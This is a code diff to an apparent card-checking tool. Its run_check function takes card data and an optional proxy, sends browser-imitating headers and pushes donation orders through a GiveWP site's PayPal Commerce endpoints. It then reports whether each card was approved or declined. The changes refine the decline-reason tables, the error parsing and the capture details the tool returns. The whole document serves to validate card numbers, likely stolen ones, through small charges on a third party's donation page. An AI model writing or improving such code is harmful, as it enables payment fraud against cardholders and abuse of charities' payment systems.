@@ -79,14 +79,14 @@ PROCESSOR_RESPONSE_REASONS = {
     '1352': 'Restricted or inactive account',
     '1360': 'Bad processing code',
     '1370': 'Invalid MCC',
-    '1380': 'Invalid expiration / expired card',
+    '1380': 'Invalid expiration',
     '1382': 'Invalid card verification value',
     '1384': 'Invalid life cycle of transaction',
     '1390': 'Invalid order',
     '1393': 'Transaction cannot be completed',
     '5100': 'Generic decline',
     '5110': 'CVV verification failed',
-    '5120': 'Insufficient funds',
+    '5120': 'Insufficient funds or available credit',
     '5130': 'Invalid PIN',
     '5135': 'Declined - PIN tries exceeded',
     '5140': 'Card closed',
@@ -221,9 +221,18 @@ PAYPAL_ISSUE_REASONS = {
     'INVALID_SECURITY_CODE': 'CVV verification failed',
     'INSUFFICIENT_FUNDS': 'Insufficient funds',
     'AVS_FAILURE': 'AVS verification failed',
-    'PAYER_ACTION_REQUIRED': 'Strong customer authentication required',
+    'PAYER_ACTION_REQUIRED': 'Payer action required (3DS / authentication)',
     'AUTHENTICATION_FAILURE': 'Strong customer authentication required',
-    'PAYER_CANNOT_PAY': 'Payer cannot pay',
+    'PAYER_CANNOT_PAY': 'Payer cannot pay this seller / transaction',
+    'PAYER_ACCOUNT_RESTRICTED': 'Payer account restricted',
+    'PAYEE_ACCOUNT_RESTRICTED': 'Payee account restricted',
+    'NOT_ENABLED_FOR_CARD_PROCESSING': 'Payee not enabled for card processing',
+    'CARD_COUNTRY_NOT_SUPPORTED': 'Card country not supported',
+    'CURRENCY_NOT_SUPPORTED_FOR_COUNTRY': 'Currency not supported for country',
+    'CURRENCY_NOT_SUPPORTED_FOR_CARD_TYPE': 'Currency not supported for card type',
+    'PAYEE_COUNTRY_NOT_SUPPORTED_FOR_PAYMENT_SOURCE': 'Payee country not supported for payment source',
+    'ACTION_DOES_NOT_MATCH_INTENT': 'Action does not match order intent',
+    'UNPROCESSABLE_ENTITY': 'Processor rejected request',
     'INVALID_ACCOUNT_STATUS': 'Invalid account status',
     'REJECTED_DUE_TO_RISK_REVERSAL': 'Rejected due to risk reversal',
     'REDIRECT_PAYER_FOR_ALTERNATE_FUNDING': 'Alternate funding required',
@@ -467,10 +476,10 @@ def text_reports_declined_capture(text):
 
 
 def find_payment_captures(payload):
-    """Return (path, dict) pairs for capture objects under payments.captures."""
+    """Return (path, dict) pairs for capture array elements only."""
     captures = []
     for path, item in iter_dicts(payload):
-        if '.payments.captures[' in path:
+        if re.search(r'\.payments\.captures\[\d+\]$', path):
             captures.append((path, item))
     return captures
 
@@ -488,6 +497,42 @@ def _decode_error_value(value):
     return value
 
 
+def readable_paypal_error(code, fallback='PayPal request failed'):
+    if not code:
+        return fallback
+    code_upper = str(code).upper()
+    reason = PAYPAL_ISSUE_REASONS.get(code_upper)
+    if reason:
+        return f'{reason} ({code_upper})'
+    return f'PayPal error: {code_upper}'
+
+
+def _error_issue_result(issue, description='', code='', http_status=422):
+    issue_upper = str(issue or '').strip().upper()
+    code = str(code or '').strip()
+    transient = issue_upper in TRANSIENT_PAYPAL_ISSUES
+    friendly = PAYPAL_ISSUE_REASONS.get(issue_upper, '')
+    if not friendly and code:
+        friendly = PROCESSOR_RESPONSE_REASONS.get(code, '')
+    if issue_upper and friendly:
+        reason = f'{friendly} ({issue_upper})'
+    elif issue_upper:
+        reason = (
+            f'{description} ({issue_upper})'
+            if description and description.lower() != issue_upper.lower()
+            else (description or issue_upper)
+        )
+    elif code:
+        reason = readable_processor_reason(code)
+    else:
+        reason = description or 'PayPal request failed'
+    return {
+        'status': 'ERROR' if transient else 'DECLINED',
+        'code': code or issue_upper,
+        'reason': reason,
+    }
+
+
 def _paypal_error_result(value, http_status=0):
     """Map a PayPal error payload (or GiveWP error) to a result dict or None."""
     value = _decode_error_value(value)
@@ -495,8 +540,9 @@ def _paypal_error_result(value, http_status=0):
         return None
     if isinstance(value, dict):
         data = value.get('data')
-        if isinstance(data, dict) and data.get('error') is not None:
-            nested = _paypal_error_result(data.get('error'), http_status)
+        if isinstance(data, dict):
+            nested_source = data.get('error') if data.get('error') is not None else data
+            nested = _paypal_error_result(nested_source, http_status)
             if nested:
                 return nested
 
@@ -511,25 +557,14 @@ def _paypal_error_result(value, http_status=0):
                 code = ''
                 if isinstance(processor, dict):
                     code = str(processor.get('response_code') or '').strip()
-                issue_upper = issue.upper()
-                if issue_upper or code:
-                    transient = issue_upper in TRANSIENT_PAYPAL_ISSUES
-                    friendly = PAYPAL_ISSUE_REASONS.get(issue_upper, '')
-                    if not friendly and code:
-                        friendly = PROCESSOR_RESPONSE_REASONS.get(code, '')
-                    if issue_upper and friendly:
-                        reason = f'{friendly} ({issue_upper})'
-                    elif issue_upper:
-                        reason = f'{friendly or description or issue_upper} ({issue_upper})' \
-                            if description and description.lower() != issue_upper.lower() \
-                            else (description or issue_upper)
-                    else:
-                        reason = readable_processor_reason(code)
-                    return {
-                        'status': 'ERROR' if transient else 'DECLINED',
-                        'code': code or issue,
-                        'reason': reason,
-                    }
+                if issue or code:
+                    return _error_issue_result(issue, description, code, http_status)
+
+        issue = str(value.get('issue') or '').strip()
+        name = str(value.get('name') or '').strip()
+        if issue or name.upper() in PAYPAL_ISSUE_REASONS or name.upper() in TRANSIENT_PAYPAL_ISSUES:
+            description = str(value.get('description') or '').strip()
+            return _error_issue_result(issue or name, description, '', http_status)
 
         error = value.get('error')
         if error is not None and error is not value:
@@ -540,7 +575,8 @@ def _paypal_error_result(value, http_status=0):
             text = str(value.get(key) or '').strip()
             if text:
                 name = str(value.get('name') or '').strip()
-                if http_status >= 500 or name in ('INTERNAL_SERVER_ERROR', 'SERVICE_UNAVAILABLE'):
+                if (http_status >= 500 or name in TRANSIENT_PAYPAL_ISSUES
+                        or name in ('INTERNAL_SERVER_ERROR', 'SERVICE_UNAVAILABLE')):
                     return {'status': 'ERROR', 'code': name, 'reason': text, 'http_error': True}
                 return {
                     'status': 'DECLINED' if http_status in (0, 200, 400, 422) else 'ERROR',
@@ -654,18 +690,42 @@ def validate_capture_response(resp, expected_order_id=None, expected_amount=DONA
             if fallback:
                 reason = fallback
 
-    if status == 'COMPLETED':
-        amount = capture.get('amount') if isinstance(capture.get('amount'), dict) else {}
-        try:
-            value = Decimal(str(amount.get('value')))
-        except (InvalidOperation, TypeError):
-            raise RuntimeError('Capture missing or invalid amount.')
-        currency = amount.get('currency_code')
-        if value != Decimal(str(expected_amount)) or currency != expected_currency:
+    amount = capture.get('amount') if isinstance(capture.get('amount'), dict) else {}
+    currency = amount.get('currency_code')
+    value = amount.get('value')
+    try:
+        if Decimal(str(value)) != Decimal(str(expected_amount)) or currency != expected_currency:
             raise RuntimeError('Capture amount or currency mismatch.')
+    except (InvalidOperation, TypeError):
+        raise RuntimeError('Capture missing or invalid amount.')
 
-    return {'status': status, 'reason': reason, 'code': code}
+    headers = getattr(resp, 'headers', None) or {}
+    debug_id = headers.get('PayPal-Debug-Id') or headers.get('Paypal-Debug-Id')
+    return {
+        'status': status,
+        'reason': reason,
+        'code': code,
+        'capture_id': capture.get('id'),
+        'order_id': expected_order_id,
+        'amount': f'{value} {currency}',
+        'processor_response': processor if isinstance(processor, dict) else {},
+        'debug_id': debug_id,
+    }
 
+
+
+def _error_run_result(err: dict, http_status: int, t0: float) -> dict:
+    elapsed = round((time.perf_counter() - t0) * 1000)
+    reason = err.get('reason') or 'PayPal request failed'
+    return {
+        'status': str(err.get('status') or 'DECLINED').upper(),
+        'code': str(err.get('code') or ''),
+        'reason': reason,
+        'message': reason,
+        'response': reason,
+        'http': http_status,
+        'elapsed': elapsed,
+    }
 
 
 def parse_card_input(raw: str):
@@ -809,11 +869,17 @@ def run_check(card_str: str, proxy: str | None = None) -> dict:
             params={'action': 'give_paypal_commerce_create_order'},
         )
         if order_response.status_code >= 400:
+            err = _response_error_result(order_response)
+            if err:
+                return _error_run_result(err, order_response.status_code, t0)
             raise RuntimeError(
                 f'Create order failed with HTTP {order_response.status_code}.'
             )
         order_payload = parse_json_response('Create order', order_response)
         if not isinstance(order_payload, dict) or not order_payload.get('success'):
+            err = _paypal_error_result(order_payload, 422)
+            if err:
+                return _error_run_result(err, order_response.status_code, t0)
             raise RuntimeError(f'Create order failed: {order_payload}')
         order_data = order_payload.get('data')
         order_id = order_data.get('id') if isinstance(order_data, dict) else None
@@ -841,6 +907,9 @@ def run_check(card_str: str, proxy: str | None = None) -> dict:
                 'verification': {
                     'method': 'SCA_WHEN_REQUIRED',
                 },
+                'customer': {
+                    'email_address': email,
+                },
             },
         }
         if billing:
@@ -855,17 +924,7 @@ def run_check(card_str: str, proxy: str | None = None) -> dict:
         if confirm_response.status_code >= 400:
             err = _response_error_result(confirm_response)
             if err:
-                elapsed = round((time.perf_counter() - t0) * 1000)
-                reason = err.get('reason') or 'Confirm payment declined'
-                return {
-                    'status': str(err.get('status') or 'DECLINED').upper(),
-                    'code': str(err.get('code') or ''),
-                    'reason': reason,
-                    'message': reason,
-                    'response': reason,
-                    'http': confirm_response.status_code,
-                    'elapsed': elapsed,
-                }
+                return _error_run_result(err, confirm_response.status_code, t0)
             raise RuntimeError(
                 f'Confirm payment failed with HTTP {confirm_response.status_code}.'
             )
@@ -874,18 +933,10 @@ def run_check(card_str: str, proxy: str | None = None) -> dict:
             status_val = confirm_payload.get('status') if isinstance(confirm_payload, dict) else None
             err = _paypal_error_result(confirm_payload, 422)
             if err:
-                elapsed = round((time.perf_counter() - t0) * 1000)
-                reason = err.get('reason') or 'Confirm payment declined'
-                return {
-                    'status': str(err.get('status') or 'DECLINED').upper(),
-                    'code': str(err.get('code') or ''),
-                    'reason': reason,
-                    'message': reason,
-                    'response': reason,
-                    'http': confirm_response.status_code,
-                    'elapsed': elapsed,
-                }
-            raise RuntimeError(f'PayPal order not approved (status={status_val}).')
+                return _error_run_result(err, confirm_response.status_code, t0)
+            raise RuntimeError(
+                readable_paypal_error(status_val, 'PayPal order not approved')
+            )
 
         approve_headers = chrome_headers(
             extra={
@@ -903,7 +954,7 @@ def run_check(card_str: str, proxy: str | None = None) -> dict:
             params={
                 'action': 'give_paypal_commerce_approve_order',
                 'order': order_id,
-                'update_amount': 'false',
+                'update_amount': '0',
             },
         )
         result = validate_capture_response(approve_response, expected_order_id=order_id)
@@ -917,6 +968,11 @@ def run_check(card_str: str, proxy: str | None = None) -> dict:
             'response': reason,
             'http': approve_response.status_code,
             'elapsed': elapsed,
+            'capture_id': result.get('capture_id'),
+            'order_id': result.get('order_id'),
+            'amount': result.get('amount'),
+            'processor_response': result.get('processor_response') or {},
+            'debug_id': result.get('debug_id'),
         }
 
 
